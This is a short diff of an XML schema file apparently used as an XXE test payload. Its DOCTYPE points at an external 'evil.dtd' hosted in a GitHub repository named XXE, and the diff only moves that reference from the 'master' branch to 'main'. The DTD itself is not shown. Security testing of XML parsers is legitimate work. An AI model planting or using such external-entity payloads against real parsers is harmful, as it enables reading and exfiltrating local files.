@@ -1,3 +1,3 @@
 <?xml version="1.0"?>
-<!DOCTYPE xsd:schema SYSTEM "https://raw.githubusercontent.com/M4rdc0re/XXE/master/evil.dtd">
+<!DOCTYPE xsd:schema SYSTEM "https://raw.githubusercontent.com/M4rdc0re/XXE/main/evil.dtd">
 <xsd:schema xmlns:xsd="http://www.w3.org/2001/XMLSchema" targetNamespace="http://evil.example/ns"/>
